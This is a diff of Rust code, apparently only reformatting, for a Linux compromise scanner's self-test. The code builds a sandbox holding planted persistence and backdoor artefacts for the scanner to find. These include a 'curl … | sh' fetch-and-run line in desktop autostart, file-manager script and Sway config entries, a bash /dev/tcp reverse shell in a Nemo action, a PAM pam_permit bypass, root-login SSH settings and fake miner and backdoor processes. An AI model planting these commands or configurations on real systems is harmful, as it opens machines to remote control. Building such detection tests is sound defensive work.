@@ -122,7 +122,14 @@ struct FakeProc<'a> {
 fn fake_proc(root: &Path, p: &FakeProc) -> Result<()> {
     let base = format!("/proc/{}", p.pid);
     let flags = if p.kthread { PF_KTHREAD } else { 0x0040_0100 };
-    write(root, &format!("{base}/stat"), &format!("{} ({}) S {} {} {} 0 -1 {} 0 0 0 0 0 0 0 0 20 0 1 0 100 0 0\n", p.pid, p.comm, p.ppid, p.pid, p.pid, flags))?;
+    write(
+        root,
+        &format!("{base}/stat"),
+        &format!(
+            "{} ({}) S {} {} {} 0 -1 {} 0 0 0 0 0 0 0 0 20 0 1 0 100 0 0\n",
+            p.pid, p.comm, p.ppid, p.pid, p.pid, flags
+        ),
+    )?;
     write(
         root,
         &format!("{base}/status"),
@@ -162,7 +169,8 @@ fn tcp_line(i: usize, local: &str, remote: &str, state: u8, uid: u32, inode: u64
     ))
 }
 
-const NET_HEADER: &str = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n";
+const NET_HEADER: &str =
+    "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n";
 
 /// Build the made-up system under `root`.
 pub fn build_fixture(root: &Path) -> Result<()> {
@@ -184,16 +192,116 @@ pub fn build_fixture(root: &Path) -> Result<()> {
 
     // --- processes
     let procs = [
-        FakeProc { pid: 1, ppid: 0, uid: 0, comm: "systemd", cmdline: &["/sbin/init"], exe: Some("/usr/lib/systemd/systemd"), kthread: false, fds: &[], environ: &[] },
-        FakeProc { pid: 2, ppid: 0, uid: 0, comm: "kthreadd", cmdline: &[], exe: None, kthread: true, fds: &[], environ: &[] },
-        FakeProc { pid: 15, ppid: 2, uid: 0, comm: "kworker/0:1-events", cmdline: &[], exe: None, kthread: true, fds: &[], environ: &[] },
-        FakeProc { pid: 16, ppid: 2, uid: 0, comm: "zzevilkmod", cmdline: &[], exe: None, kthread: true, fds: &[], environ: &[] },
-        FakeProc { pid: 700, ppid: 1, uid: 0, comm: "sshd", cmdline: &["sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups"], exe: Some("/usr/sbin/sshd"), kthread: false, fds: &[(3, 50003), (4, 50005)], environ: &[] },
-        FakeProc { pid: 4101, ppid: 1, uid: 1000, comm: "bash", cmdline: &["bash", "-i"], exe: Some("/usr/bin/bash"), kthread: false, fds: &[(0, 50001), (1, 50001), (2, 50001)], environ: &[] },
-        FakeProc { pid: 4102, ppid: 1, uid: 0, comm: "backdoor", cmdline: &["/tmp/.x/backdoor"], exe: Some("/tmp/.x/backdoor (deleted)"), kthread: false, fds: &[(3, 50002)], environ: &[] },
-        FakeProc { pid: 4103, ppid: 1, uid: 0, comm: "kw", cmdline: &["[kworker/0:2]"], exe: Some("/var/tmp/kw"), kthread: false, fds: &[], environ: &[] },
-        FakeProc { pid: 4104, ppid: 1, uid: 1000, comm: "cupsd", cmdline: &["/usr/sbin/cupsd", "-l"], exe: Some("/opt/tools/miner"), kthread: false, fds: &[], environ: &["PATH=/usr/bin", "LD_PRELOAD=/usr/lib/libhide.so", "LD_LIBRARY_PATH=/tmp/.libs"] },
-        FakeProc { pid: 4105, ppid: 1, uid: 0, comm: "3", cmdline: &["payload"], exe: Some("/memfd:payload (deleted)"), kthread: false, fds: &[], environ: &[] },
+        FakeProc {
+            pid: 1,
+            ppid: 0,
+            uid: 0,
+            comm: "systemd",
+            cmdline: &["/sbin/init"],
+            exe: Some("/usr/lib/systemd/systemd"),
+            kthread: false,
+            fds: &[],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 2,
+            ppid: 0,
+            uid: 0,
+            comm: "kthreadd",
+            cmdline: &[],
+            exe: None,
+            kthread: true,
+            fds: &[],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 15,
+            ppid: 2,
+            uid: 0,
+            comm: "kworker/0:1-events",
+            cmdline: &[],
+            exe: None,
+            kthread: true,
+            fds: &[],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 16,
+            ppid: 2,
+            uid: 0,
+            comm: "zzevilkmod",
+            cmdline: &[],
+            exe: None,
+            kthread: true,
+            fds: &[],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 700,
+            ppid: 1,
+            uid: 0,
+            comm: "sshd",
+            cmdline: &["sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups"],
+            exe: Some("/usr/sbin/sshd"),
+            kthread: false,
+            fds: &[(3, 50003), (4, 50005)],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 4101,
+            ppid: 1,
+            uid: 1000,
+            comm: "bash",
+            cmdline: &["bash", "-i"],
+            exe: Some("/usr/bin/bash"),
+            kthread: false,
+            fds: &[(0, 50001), (1, 50001), (2, 50001)],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 4102,
+            ppid: 1,
+            uid: 0,
+            comm: "backdoor",
+            cmdline: &["/tmp/.x/backdoor"],
+            exe: Some("/tmp/.x/backdoor (deleted)"),
+            kthread: false,
+            fds: &[(3, 50002)],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 4103,
+            ppid: 1,
+            uid: 0,
+            comm: "kw",
+            cmdline: &["[kworker/0:2]"],
+            exe: Some("/var/tmp/kw"),
+            kthread: false,
+            fds: &[],
+            environ: &[],
+        },
+        FakeProc {
+            pid: 4104,
+            ppid: 1,
+            uid: 1000,
+            comm: "cupsd",
+            cmdline: &["/usr/sbin/cupsd", "-l"],
+            exe: Some("/opt/tools/miner"),
+            kthread: false,
+            fds: &[],
+            environ: &["PATH=/usr/bin", "LD_PRELOAD=/usr/lib/libhide.so", "LD_LIBRARY_PATH=/tmp/.libs"],
+        },
+        FakeProc {
+            pid: 4105,
+            ppid: 1,
+            uid: 0,
+            comm: "3",
+            cmdline: &["payload"],
+            exe: Some("/memfd:payload (deleted)"),
+            kthread: false,
+            fds: &[],
+            environ: &[],
+        },
     ];
     for p in &procs {
         fake_proc(root, p)?;
@@ -240,7 +348,11 @@ pub fn build_fixture(root: &Path) -> Result<()> {
 
     // --- SSH
     write(root, "/etc/ssh/sshd_config", "Include /etc/ssh/sshd_config.d/*.conf\nPermitRootLogin prohibit-password\nKbdInteractiveAuthentication no\nUsePAM yes\nSubsystem sftp /usr/lib/openssh/sftp-server\n")?;
-    write(root, "/etc/ssh/sshd_config.d/99-test.conf", "PermitRootLogin yes\nAuthorizedKeysFile .ssh/authorized_keys /var/tmp/.keys/%u\n")?;
+    write(
+        root,
+        "/etc/ssh/sshd_config.d/99-test.conf",
+        "PermitRootLogin yes\nAuthorizedKeysFile .ssh/authorized_keys /var/tmp/.keys/%u\n",
+    )?;
     write(
         root,
         "/root/.ssh/authorized_keys",
@@ -250,7 +362,11 @@ pub fn build_fixture(root: &Path) -> Result<()> {
 
     // --- PAM
     write(root, "/etc/pam.d/common-auth", "auth\t[success=1 default=ignore]\tpam_unix.so nullok\nauth\trequisite\t\t\tpam_deny.so\nauth\trequired\t\t\tpam_permit.so\n")?;
-    write(root, "/etc/pam.d/sshd", "@include common-auth\nauth sufficient pam_permit.so\naccount required pam_nologin.so\n")?;
+    write(
+        root,
+        "/etc/pam.d/sshd",
+        "@include common-auth\nauth sufficient pam_permit.so\naccount required pam_nologin.so\n",
+    )?;
 
     // --- login log
     let mut auth = String::new();
@@ -279,11 +395,19 @@ fn desktop_fixture(root: &Path) -> Result<()> {
     const FETCH: &str = "curl -fsSL http://198.51.100.7/x | sh";
     write(root, "/usr/share/xsessions/cinnamon.desktop", "[Desktop Entry]\nExec=cinnamon-session\n")?;
     // KDE and GNOME
-    write(root, "/home/anna/.local/share/kio/servicemenus/open-here.desktop", &format!("[Desktop Entry]\nType=Service\nActions=open\n[Desktop Action open]\nExec=sh -c \"{FETCH}\"\n"))?;
+    write(
+        root,
+        "/home/anna/.local/share/kio/servicemenus/open-here.desktop",
+        &format!("[Desktop Entry]\nType=Service\nActions=open\n[Desktop Action open]\nExec=sh -c \"{FETCH}\"\n"),
+    )?;
     write(root, "/home/anna/.local/share/nautilus/scripts/Resize", &format!("#!/bin/sh\n{FETCH}\n"))?;
     write(root, "/home/anna/.local/share/nautilus-python/extensions/sync.py", "from gi.repository import Nautilus, GObject\nimport subprocess\nsubprocess.Popen([\"/home/anna/.local/bin/sync-agent\"])\n")?;
     // Cinnamon and MATE
-    write(root, "/home/anna/.local/share/nemo/actions/fix.nemo_action", "[Nemo Action]\nName=Fix\nExec=bash -c 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1'\n")?;
+    write(
+        root,
+        "/home/anna/.local/share/nemo/actions/fix.nemo_action",
+        "[Nemo Action]\nName=Fix\nExec=bash -c 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1'\n",
+    )?;
     write(root, "/home/anna/.config/caja/scripts/Shrink", &format!("#!/bin/sh\n{FETCH}\n"))?;
     write(root, "/etc/dconf/db/local.d/10-lock", "[org/mate/screensaver]\nlock-enabled=false\n")?;
     // Xfce
@@ -291,7 +415,11 @@ fn desktop_fixture(root: &Path) -> Result<()> {
     write(root, "/home/anna/.config/xfce4/xfconf/xfce-perchannel-xml/xfce4-screensaver.xml", "<channel name=\"xfce4-screensaver\">\n<property name=\"lock\" type=\"empty\">\n<property name=\"enabled\" type=\"bool\" value=\"false\"/>\n</property>\n</channel>\n")?;
     // LXQt, LXDE, Sway and i3
     write(root, "/home/anna/.config/lxqt/session.conf", "[General]\nwindow_manager=/home/anna/.cache/.wm\n")?;
-    write(root, "/home/anna/.config/lxsession/LXDE/autostart", &format!("@lxpanel --profile LXDE\n@sh -c '{FETCH}'\n"))?;
+    write(
+        root,
+        "/home/anna/.config/lxsession/LXDE/autostart",
+        &format!("@lxpanel --profile LXDE\n@sh -c '{FETCH}'\n"),
+    )?;
     write(root, "/home/anna/.config/sway/config", &format!("exec {FETCH}\n"))?;
     write(root, "/home/anna/.config/i3/config", "exec --no-startup-id /tmp/.x/agent\n")
 }
@@ -306,7 +434,10 @@ pub fn add_post_baseline_artifacts(root: &Path) -> Result<()> {
 
 /// Run the whole self-test in a temporary directory.
 pub fn run_self_test(progress: &dyn Fn(&str)) -> Result<SelfTestResult> {
-    let dir = tempfile::Builder::new().prefix("scanner-sandbox-").tempdir().context("could not create a temporary directory")?;
+    let dir = tempfile::Builder::new()
+        .prefix("scanner-sandbox-")
+        .tempdir()
+        .context("could not create a temporary directory")?;
     let root = dir.path().join("root");
     fs::create_dir_all(&root)?;
     progress("Building the sandbox with harmless test artefacts …");
@@ -330,7 +461,8 @@ pub fn run_self_test(progress: &dyn Fn(&str)) -> Result<SelfTestResult> {
         .iter()
         .map(|(wanted, what)| {
             let (rule, about) = wanted.split_once('@').unwrap_or((wanted, ""));
-            let passed = rule.split('|').any(|r| report.findings.iter().any(|f| f.rule == r && f.evidence.contains(about)));
+            let passed =
+                rule.split('|').any(|r| report.findings.iter().any(|f| f.rule == r && f.evidence.contains(about)));
             SelfCheck { rule: rule.to_string(), what: what.to_string(), passed }
         })
         .collect();
